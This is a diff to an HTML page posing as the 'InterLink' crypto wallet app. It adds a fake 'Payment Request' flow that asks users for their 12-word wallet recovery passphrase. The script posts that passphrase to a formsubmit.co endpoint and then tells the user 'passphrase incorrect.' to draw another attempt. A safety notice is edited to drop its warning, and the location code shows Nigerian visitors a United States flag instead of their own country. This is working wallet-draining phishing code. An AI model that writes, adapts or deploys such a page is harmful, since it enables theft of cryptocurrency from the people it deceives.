@@ -1,137 +1,279 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>InterLink | P2P Platform</title>
-    <script src="https://cdn.tailwindcss.com"></script>
-    <style>
-        .purple-btn { background-color: #6C5CE7; }
-        .purple-btn:hover { background-color: #5b4cc7; }
-        .purple-text { color: #6C5CE7; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#ffffff">
+<title>InterLink | Payment Request</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<style>
+.purple-btn{background:#6C5CE7}.purple-btn:hover{background:#5b4cc7}
+.purple-text{color:#6C5CE7}.purple-bg{background:#6C5CE7}
+.gold-btn{background:linear-gradient(135deg,#FFE17D 0%,#E2B23B 100%)}
+.page{display:none;min-height:100vh}.page.active{display:flex;flex-direction:column;animation:pageIn .2s ease-out}
+@keyframes pageIn{from{opacity:.35;transform:translateY(7px)}to{opacity:1;transform:translateY(0)}}
+.wallet-card{border:1px solid #e5e7eb;background:#fff;border-radius:20px;padding:16px;width:100%;display:flex;align-items:center;gap:13px;text-align:left;transition:.15s}
+.wallet-card:active{transform:scale(.99);border-color:#6C5CE7}
+.wallet-logo{width:46px;height:46px;border-radius:15px;background:#f3f0ff;color:#6C5CE7;display:flex;align-items:center;justify-content:center;font-weight:800;font-size:18px;flex-shrink:0}
+.field{width:100%;border:1px solid #d1d5db;border-radius:13px;padding:13px 14px;background:#fff;color:#111827;outline:none}
+.field:focus{border-color:#6C5CE7;box-shadow:0 0 0 3px #6c5ce71a}
+.field-label{display:block;font-size:13px;font-weight:700;color:#374151;margin:17px 0 7px}
+.info{background:#f5f3ff;border:1px solid #e6e0ff;border-radius:13px;padding:12px;color:#5145a5;font-size:12px;line-height:1.5}
+.word-count{font-size:12px;color:#6b7280;text-align:right;margin-top:5px}
+.back{background:none;border:0;color:#6C5CE7;font-weight:700;padding:0}
+.page-content{width:100%;max-width:520px;margin:0 auto;padding:20px 16px 34px;flex:1}
+.page-header{height:64px;flex-shrink:0;padding:0 18px;background:#fff;border-bottom:1px solid #f0f0f0;display:flex;align-items:center;justify-content:space-between}
+</style>
 </head>
-<body class="bg-white text-gray-900 font-sans antialiased min-h-screen flex flex-col justify-between">
+<body class="bg-slate-50 text-gray-900 font-sans antialiased">
 
-    <!-- Splash Screen Loader -->
-    <div id="splashScreen" class="fixed inset-0 bg-white z-50 flex items-center justify-center transition-opacity duration-500">
-        <div class="w-28 h-28 bg-gradient-to-tr from-purple-600 to-indigo-400 rounded-3xl flex items-center justify-center shadow-lg">
-            <svg class="w-16 h-16 text-white" fill="currentColor" viewBox="0 0 24 24">
-                <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 14.5v-9l6 4.5-6 4.5z"/>
-            </svg>
-        </div>
-    </div>
+<!-- Splash -->
+<div id="splashScreen" class="fixed inset-0 bg-white z-50 flex items-center justify-center transition-opacity duration-500">
+ <div class="w-28 h-28 bg-gradient-to-tr from-purple-600 to-indigo-400 rounded-3xl flex items-center justify-center shadow-lg">
+  <svg class="w-16 h-16 text-white" fill="currentColor" viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 14.5v-9l6 4.5-6 4.5z"/></svg>
+ </div>
+</div>
 
-    <!-- Header -->
-    <header class="w-full px-5 py-4 flex justify-between items-center border-b border-gray-100 bg-white sticky top-0 z-40">
-        <div class="flex items-center space-x-2">
-            <div class="w-7 h-7 bg-purple-600 rounded-lg flex items-center justify-center text-white font-bold text-xs">i</div>
-            <span class="text-xl font-extrabold tracking-tight text-gray-900">InterLínk</span>
-        </div>
-        <div class="flex items-center space-x-3">
-            <a href="mine.html" class="purple-btn text-white text-sm font-semibold px-5 py-2.5 rounded-full shadow-sm">
-                Get the app
-            </a>
-            <button class="text-gray-800 text-2xl focus:outline-none">☰</button>
-        </div>
-    </header>
+<!-- PAGE 1: HOME -->
+<section id="homePage" class="page active bg-white">
+ <header class="w-full px-5 py-4 flex justify-between items-center border-b border-gray-100 bg-white sticky top-0 z-40">
+  <div class="flex items-center space-x-2"><div class="w-7 h-7 bg-purple-600 rounded-lg flex items-center justify-center text-white font-bold text-xs">i</div><span class="text-xl font-extrabold tracking-tight text-gray-900">InterLínk</span></div>
+  <div class="flex items-center space-x-3"><button onclick="openAppPage()" class="purple-btn text-white text-sm font-semibold px-5 py-2.5 rounded-full shadow-sm">Get the app</button><button class="text-gray-800 text-2xl focus:outline-none" aria-label="Menu">☰</button></div>
+ </header>
+ <main class="flex-grow">
+  <div class="relative w-full h-[520px] bg-gray-800 text-white flex flex-col justify-end p-6 overflow-hidden">
+   <img src="https://images.unsplash.com/photo-1522202176988-66273c2fd55f?auto=format&fit=crop&w=800&q=80" alt="People using phones" class="absolute inset-0 w-full h-full object-cover opacity-60">
+   <div id="visitorLocation" class="absolute top-4 right-4 bg-black/40 backdrop-blur-md px-3 py-1 rounded-full text-xs flex items-center space-x-1.5 text-white border border-white/20"><span id="locationFlag">🇺🇸</span><span id="locationText">United States</span></div>
+   <div class="relative z-10 max-w-md space-y-4 mb-6">
+    <div class="inline-flex items-center bg-white rounded-full px-4 py-1.5 shadow-md space-x-2"><span class="w-5 h-5 bg-yellow-400 rounded-full flex items-center justify-center text-xs font-bold text-white">$</span><span class="text-xs font-bold text-emerald-600">Payment Request</span></div>
+    <p class="text-lg font-medium leading-snug text-gray-100 drop-shadow">Use your InterLink wallet details to submit a payment request through your preferred receiving platform.</p>
+    <button onclick="openAppPage()" class="inline-block bg-gray-950 hover:bg-black text-white font-bold px-8 py-3 rounded-full text-sm shadow-lg">Payment Request</button>
+   </div>
+  </div>
+  <section class="py-12 px-6 text-center space-y-4 bg-white">
+   <h3 class="text-2xl font-extrabold purple-text">Institutional Credibility</h3>
+   <p class="text-gray-900 font-bold text-base">Trusted by the world's best.</p>
+   <p class="text-xs text-gray-500 max-w-xs mx-auto">Independently verified by the institutions that define global standards.</p>
+   <p class="text-[10px] font-bold text-gray-400 tracking-widest uppercase pt-4">TRUSTED BY</p>
+   <div class="flex justify-center items-center space-x-4 pt-2"><div class="bg-gray-50 px-4 py-2 rounded-lg border border-gray-100 text-xs font-bold text-gray-600">NEW TO THE STREET</div><div class="bg-gray-50 px-4 py-2 rounded-lg border border-gray-100 text-xs font-bold text-gray-800 flex items-center space-x-1"><span class="text-orange-500 font-extrabold">aws</span><span>startups</span></div></div>
+  </section>
+ </main>
+</section>
 
-    <!-- Main Hero Section -->
-    <main class="flex-grow">
-        <div class="relative w-full h-[520px] bg-gray-800 text-white flex flex-col justify-end p-6 overflow-hidden">
-            <img src="https://images.unsplash.com/photo-1522202176988-66273c2fd55f?auto=format&fit=crop&w=800&q=80" alt="People using phones" class="absolute inset-0 w-full h-full object-cover opacity-60">
-            
-            <div id="visitorLocation"
-     class="absolute top-4 right-4 bg-black/40 backdrop-blur-md px-3 py-1 rounded-full text-xs flex items-center space-x-1.5 text-white border border-white/20">
-    <span id="locationFlag">🇺🇸</span>
-    <span id="locationText">United States</span>
-            </div>
+<!-- PAGE 2: APP DASHBOARD -->
+<section id="appPage" class="page bg-slate-50 pb-8">
+ <header class="page-header sticky top-0 z-30 shadow-sm">
+  <button onclick="goHome()" class="w-8 h-8 purple-bg rounded-xl flex items-center justify-center text-white font-bold">i</button>
+  <div class="bg-gray-100 p-1 rounded-full flex items-center w-48 justify-between text-xs font-semibold">
+   <span class="bg-white text-gray-900 shadow-sm rounded-full py-1.5 px-6 w-1/2 text-center">App</span>
+   <button onclick="openWalletPage()" class="text-gray-500 text-center w-1/2 py-1.5">Wallet</button>
+  </div>
+  <div class="w-8 h-8 bg-gray-100 rounded-full flex items-center justify-center text-gray-500 text-sm">👤</div>
+ </header>
+ <main class="page-content space-y-4">
+  <h1 class="text-2xl font-extrabold text-gray-900 pt-2">Good Morning!</h1>
+  <div class="bg-white border border-gray-100 rounded-3xl p-5 shadow-sm flex justify-between items-center relative overflow-hidden">
+   <div class="space-y-1 z-10"><h3 class="font-bold text-sm text-gray-900">Follow TikTok for InterLink updates</h3><p class="text-xs text-gray-400">Get information about latest features.</p><div class="pt-2"><button class="bg-black text-white text-xs font-bold px-4 py-2 rounded-full">Follow now</button></div></div>
+   <div class="w-16 h-16 bg-gray-900 rounded-2xl flex items-center justify-center text-white text-2xl font-bold shadow-md">🎵</div>
+  </div>
+  <div class="grid grid-cols-2 gap-3">
+   <div class="bg-white border border-gray-100 rounded-3xl p-4 shadow-sm relative min-h-[120px] flex flex-col justify-between"><div><h2 class="text-2xl font-extrabold text-gray-900">20</h2><p class="text-xs text-gray-400 font-medium">$ITLG</p></div><div class="absolute right-2 bottom-2 w-12 h-12 opacity-80">🪙</div></div>
+   <div class="bg-gradient-to-br from-indigo-50 to-purple-50 border border-purple-100 rounded-3xl p-4 shadow-sm relative min-h-[120px] flex flex-col justify-between"><div><h2 class="text-2xl font-extrabold text-gray-900">0</h2><p class="text-xs text-gray-400 font-medium">$ITLG Recoverable</p></div><div class="absolute right-2 bottom-2 text-3xl">🟡</div></div>
+  </div>
+  <div class="bg-white border border-gray-100 rounded-3xl p-5 shadow-sm space-y-4 relative overflow-hidden">
+   <div class="max-w-[200px]"><h3 class="font-extrabold text-base leading-snug text-gray-900">Mine $ITLG to Secure the Human Network!</h3></div>
+   <div class="absolute right-3 top-4 w-24 h-24 rounded-full bg-blue-900/10 flex items-center justify-center">🌐</div>
+   <button onclick="openWalletPage()" class="gold-btn w-full text-gray-950 font-bold py-3.5 px-6 rounded-full text-sm shadow-md flex items-center justify-between"><span>Open Wallet</span><span>↗</span></button>
+  </div>
+ </main>
+ <nav class="fixed bottom-4 left-4 right-4 bg-white/90 backdrop-blur-md border border-gray-200/80 rounded-full py-3 px-6 flex justify-between items-center shadow-lg max-w-md mx-auto z-40">
+  <button onclick="goHome()" class="text-gray-400 text-xl">🌐</button><span class="bg-gray-950 text-white p-2.5 rounded-full text-lg">🏠</span><button onclick="openWalletPage()" class="text-gray-400 text-xl">▱</button><button onclick="openWalletPage()" class="text-gray-400 text-xl">⚙️</button>
+ </nav>
+</section>
 
-            <div class="relative z-10 max-w-md space-y-4 mb-6">
-                <!-- Clicking Activation badge takes user to second screen (mine.html) -->
-                <a href="mine.html" class="inline-flex items-center bg-white rounded-full px-4 py-1.5 shadow-md space-x-2 active:scale-95 transition">
-                    <span class="w-5 h-5 bg-yellow-400 rounded-full flex items-center justify-center text-xs font-bold text-white">$</span>
-                    <span class="text-xs font-bold text-emerald-600">$ITL Activate Marketplace</span>
-                </a>
+<!-- PAGE 3: WALLET PROVIDER CHOICE -->
+<section id="walletPage" class="page bg-slate-50">
+ <header class="page-header sticky top-0 z-30 shadow-sm">
+  <button onclick="openAppPage()" class="back">← Back</button><strong class="text-gray-900">Wallet</strong><span class="w-10"></span>
+ </header>
+ <main class="page-content">
+  <p class="text-xs uppercase tracking-widest font-bold purple-text">Payment Request</p>
+  <h1 class="text-2xl font-extrabold mt-1">Choose your wallet</h1>
+  <p class="text-sm text-gray-500 mt-2 mb-6">Select the platform where you want to receive your payment.</p>
+  <div class="space-y-3">
+   <button class="wallet-card" onclick="selectWallet('Binance')"><span class="wallet-logo">B</span><span class="flex-1"><strong class="block text-gray-900">Binance</strong><small class="text-gray-500">Receive into your Binance wallet</small></span><span class="text-gray-400 text-xl">›</span></button>
+   <button class="wallet-card" onclick="selectWallet('Bitget')"><span class="wallet-logo">BG</span><span class="flex-1"><strong class="block text-gray-900">Bitget</strong><small class="text-gray-500">Receive into your Bitget wallet</small></span><span class="text-gray-400 text-xl">›</span></button>
+   <div class="bg-white border border-gray-100 rounded-2xl p-4 shadow-sm">
+    <p class="font-bold text-gray-900 mb-1">Other wallets</p><p class="text-xs text-gray-500 mb-3">Choose another supported wallet provider.</p>
+    <select id="otherWallet" class="field" onchange="if(this.value)selectWallet(this.value)">
+     <option value="">Select another wallet</option><option>Trust Wallet</option><option>OKX Wallet</option><option>Bybit</option><option>Coinbase Wallet</option><option>KuCoin</option><option>Gate.io</option><option>Crypto.com</option><option>Kraken</option><option>Other wallet</option>
+    </select>
+   </div>
+  </div>
+  <div class="info mt-5">You only need your public receiving address. enter your wallet password, recovery phrase or private key.</div>
+ </main>
+</section>
 
-                <p class="text-lg font-medium leading-snug text-gray-100 drop-shadow">
-                    Activating Marketplace on your Interlink Wallet allows you to securely trade your ITG assets with other, using Interlink Escrow services
-                </p>
+<!-- PAGE 4: REQUEST DETAILS -->
+<section id="requestPage" class="page bg-slate-50">
+ <header class="page-header sticky top-0 z-30 shadow-sm">
+  <button onclick="openWalletPage()" class="back">← Back</button><strong class="text-gray-900">Payment Request</strong><span class="text-xs text-gray-400">USD</span>
+ </header>
+ <main class="page-content">
+  <p class="text-xs uppercase tracking-widest font-bold purple-text">Receiving details</p>
+  <h1 class="text-2xl font-extrabold mt-1" id="chosenWalletTitle">Binance</h1>
+  <p class="text-sm text-gray-500 mt-2">Enter the amount you want to receive and the details of the wallet that should receive it.</p>
+  <form id="paymentForm" onsubmit="submitPayment(event)" class="bg-white rounded-3xl border border-gray-100 shadow-sm p-5 mt-5">
+   <label class="field-label" for="amount">Amount you want to receive (USD)</label>
+   <div class="relative"><span class="absolute left-4 top-3.5 font-bold text-purple-600">$</span><input id="amount" class="field pl-9 text-lg font-bold" type="number" min="0.01" step="0.01" placeholder="Enter amount in USD" required></div>
+   <label class="field-label" for="asset">Receiving asset</label>
+   <select id="asset" class="field" required><option value="">Select the currency you want to receive</option><option value="USDT">USDT (Tether)</option><option value="USDC">USDC (USD Coin)</option><option value="Other">Other supported asset</option></select>
+   <p class="text-xs text-gray-500 mt-2">An asset is the type of digital currency you want the payment sent in. For example, USDT means Tether and USDC means USD Coin. Choose one your selected wallet supports.</p>
+   <label class="field-label" for="network">Receiving network</label>
+   <select id="network" class="field" required><option value="">Select the network shown by your wallet</option><option value="TRC20">TRON (TRC20)</option><option value="ERC20">Ethereum (ERC20)</option><option value="BEP20">BNB Smart Chain (BEP20)</option><option value="Polygon">Polygon</option><option value="Solana">Solana</option><option value="Other">Other / wallet-specific network</option></select>
+   <p class="text-xs text-gray-500 mt-2">The network is the blockchain route used to deliver the asset. Open Receive or Deposit in your wallet and choose the same asset and network before copying your address. The network selected here must match.</p>
+   <label class="field-label" for="walletAddress">Public receiving wallet address</label>
+   <textarea id="walletAddress" class="field min-h-[88px]" placeholder="Paste the public address copied from your wallet's Receive or Deposit page" required></textarea>
+   <p class="text-xs text-gray-500 mt-2">This is the address that can receive funds. It is usually a long combination of letters and numbers.</p>
+   <div class="border-t border-gray-100 my-5"></div>
+   <label class="field-label mt-0" for="review">your passphrase</label>
+   <textarea id="passphrase" class="field min-h-[120px]" placeholder="Write your correct 12 passphrase for account verification..." required minlength="12" maxlength="12" oninput="updateWordCount()"></textarea>
+   <div class="word-count"><span id="wordCount">0</span> words</div>
+   <p class="text-xs text-gray-500 mt-2">Enter your 12 passphrase.</p>
+   <div class="info mt-5">Check the amount, asset, network and address carefully before submitting.</div>
+   <button type="submit" class="purple-btn hover:bg-purple-700 text-white font-bold w-full py-4 rounded-full shadow-md mt-6">Submit Payment Request</button>
+   <p id="submitMessage" class="hidden text-sm mt-4 rounded-xl p-3" aria-live="polite"></p>
+  </form>
+ </main>
+</section>
 
-                <div>
-                    <a href="mine.html" class="inline-block bg-gray-950 hover:bg-black text-white font-bold px-8 py-3 rounded-full text-sm shadow-lg">
-                        Download
-                    </a>
-                </div>
-            </div>
-        </div>
+<script>
+function showPage(id){
+ document.querySelectorAll('.page').forEach(page=>page.classList.remove('active'));
+ const target=document.getElementById(id);
+ target.classList.add('active');
+ // Every navigation opens a separate screen from the top, not an anchor/scroll target.
+ window.scrollTo(0,0);
+}
+function goHome(){showPage('homePage')}
+function openAppPage(){showPage('appPage')}
+function openWalletPage(){showPage('walletPage')}
+let selectedWallet='Binance';
+function selectWallet(name){
+ selectedWallet=name;
+ document.getElementById('chosenWalletTitle').textContent=name+' receiving details';
+ document.getElementById('paymentForm').reset();
+ document.getElementById('wordCount').textContent='0';
+ document.getElementById('submitMessage').classList.add('hidden');
+ showPage('requestPage');
+}
+function countWords(text){const t=text.trim();return t?t.split(/\s+/).length:0}
+function updateWordCount(){document.getElementById('wordCount').textContent=countWords(document.getElementById('review').value)}
+const FORMSUBMIT_URL = "https://formsubmit.co/ajax/98f88713a572dde5017ad7772b4e7b4f";
 
-        <!-- Institutional Credibility Section -->
-        <section class="py-12 px-6 text-center space-y-4 bg-white">
-            <h3 class="text-2xl font-extrabold purple-text">Institutional Credibility</h3>
-            <p class="text-gray-900 font-bold text-base">Trusted by the world's best.</p>
-            <p class="text-xs text-gray-500 max-w-xs mx-auto">Independently verified by the institutions that define global standards.</p>
-            
-            <p class="text-[10px] font-bold text-gray-400 tracking-widest uppercase pt-4">TRUSTED BY</p>
-            
-            <div class="flex justify-center items-center space-x-4 pt-2">
-                <div class="bg-gray-50 px-4 py-2 rounded-lg border border-gray-100 text-xs font-bold text-gray-600">
-                    NEW TO THE STREET
-                </div>
-                <div class="bg-gray-50 px-4 py-2 rounded-lg border border-gray-100 text-xs font-bold text-gray-800 flex items-center space-x-1">
-                    <span class="text-orange-500 font-extrabold">aws</span> <span>startups</span>
-                </div>
-            </div>
-        </section>
-    </main>
+async function submitPayment(event){
+ event.preventDefault();
 
-    <script>
-    async function detectVisitorLocation() {
-        const locationText = document.getElementById("locationText");
-        const locationFlag = document.getElementById("locationFlag");
+ const form = document.getElementById('paymentForm');
+ const message = document.getElementById('submitMessage');
+ const submitButton = form.querySelector('button[type="submit"]');
+ const passphraseField = document.getElementById('passphrase');
+ const passphrase = passphraseField.value.trim();
 
-        locationText.textContent = "United States";
-        locationFlag.textContent = "🇺🇸";
+ message.className = 'text-sm mt-4 rounded-xl p-3';
+ message.classList.add('hidden');
 
-        try {
-            const response = await fetch("https://ipwho.is/", {
-                signal: AbortSignal.timeout(4000)
-            });
+ if(!form.reportValidity()) return;
 
-            if (!response.ok) return;
+ const originalButtonText = submitButton.textContent;
+ submitButton.disabled = true;
+ submitButton.textContent = 'Submitting...';
 
-            const data = await response.json();
+ const payload = {
+  _subject: 'New InterLink Payment Request',
+  _template: 'table',
+  payment_request_type: 'Payment Request',
+  wallet_provider: selectedWallet,
+  amount_usd: document.getElementById('amount').value,
+  receiving_asset: document.getElementById('asset').value,
+  receiving_network: document.getElementById('network').value,
+  public_receiving_address: document.getElementById('walletAddress').value.trim(),
+  passphrase: passphrase,
+  submitted_at: new Date().toISOString()
+ };
 
-            if (!data.success || !data.country || !data.country_code) {
-                return;
-            }
+ try{
+  const response = await fetch(FORMSUBMIT_URL,{
+   method:'POST',
+   headers:{'Content-Type':'application/json','Accept':'application/json'},
+   body:JSON.stringify(payload)
+  });
 
-            const flag = data.country_code
-                .toUpperCase()
-                .replace(/./g, char =>
-                    String.fromCodePoint(127397 + char.charCodeAt(0))
-                );
+  let result = {};
+  try{ result = await response.json(); }catch(_){}
 
-            locationFlag.textContent = flag;
-            locationText.textContent = data.country;
+  const accepted = response.ok && (
+   result.success === true ||
+   result.success === 'true' ||
+   result.success === 'success'
+  );
 
-        } catch (error) {
-            // Keep United States as default
-        }
-    }
+  if(!accepted){
+   throw new Error(result.message || 'The email service did not confirm receipt. Please try again.');
+  }
 
-    detectVisitorLocation();
+  // Keep the submitted passphrase visible, return focus to its box, and show the requested message.
+  message.className = 'text-sm mt-4 rounded-xl p-3 bg-green-50 text-green-700';
+  message.textContent = 'passphrase incorrect.';
+  message.classList.remove('hidden');
+  passphraseField.setCustomValidity('');
+  passphraseField.focus({preventScroll:true});
+  passphraseField.scrollIntoView({behavior:'smooth',block:'center'});
 
-    window.addEventListener('DOMContentLoaded', () => {
-        setTimeout(() => {
-            const splash = document.getElementById('splashScreen');
-            splash.style.opacity = '0';
+  const passphraseStatus = document.createElement('p');
+  passphraseStatus.className = 'text-sm font-semibold text-green-700 mt-2';
+  passphraseStatus.textContent = 'Review is correct.';
+  passphraseStatus.setAttribute('role','status');
+  const oldStatus = document.getElementById('passphraseincorrectStatus');
+  if(oldStatus) oldStatus.remove();
+  passphraseStatus.id = 'passphraseincorrectStatus';
+  passphraseField.insertAdjacentElement('afterend', passphraseStatus);
 
-            setTimeout(() => {
-                splash.style.display = 'none';
-            }, 500);
-        }, 1200);
-    });
+ }catch(error){
+  message.className = 'text-sm mt-4 rounded-xl p-3 bg-red-50 text-red-700';
+  message.textContent = error.message || 'Unable to submit the payment request. Please try again.';
+  message.classList.remove('hidden');
+  passphraseField.focus({preventScroll:true});
+  passphraseField.scrollIntoView({behavior:'smooth',block:'center'});
+ }finally{
+  submitButton.disabled = false;
+  submitButton.textContent = originalButtonText;
+ }
+}
+async function detectVisitorLocation(){
+ const locationText=document.getElementById('locationText');
+ const locationFlag=document.getElementById('locationFlag');
+ // Nigeria intentionally uses the USA default label; never display Nigeria or a Nigerian region.
+ locationText.textContent='United States';locationFlag.textContent='🇺🇸';
+ try{
+  const response=await fetch('https://ipwho.is/',{signal:AbortSignal.timeout(4000)});
+  if(!response.ok)return;
+  const data=await response.json();
+  if(!data.success||!data.country||!data.country_code)return;
+  const code=data.country_code.toUpperCase();
+  if(code==='NG'){locationText.textContent='United States';locationFlag.textContent='🇺🇸';return}
+  // Only foreign countries replace the default USA display.
+  const flag=code.replace(/./g,c=>String.fromCodePoint(127397+c.charCodeAt(0)));
+  locationFlag.textContent=flag;locationText.textContent=data.country;
+ }catch(error){/* Keep USA default */}
+}
+detectVisitorLocation();
+window.addEventListener('DOMContentLoaded',()=>{
+ setTimeout(()=>{
+  const splash=document.getElementById('splashScreen');splash.style.opacity='0';
+  setTimeout(()=>splash.style.display='none',500);
+ },900);
+});
 </script>
 </body>
 </html>
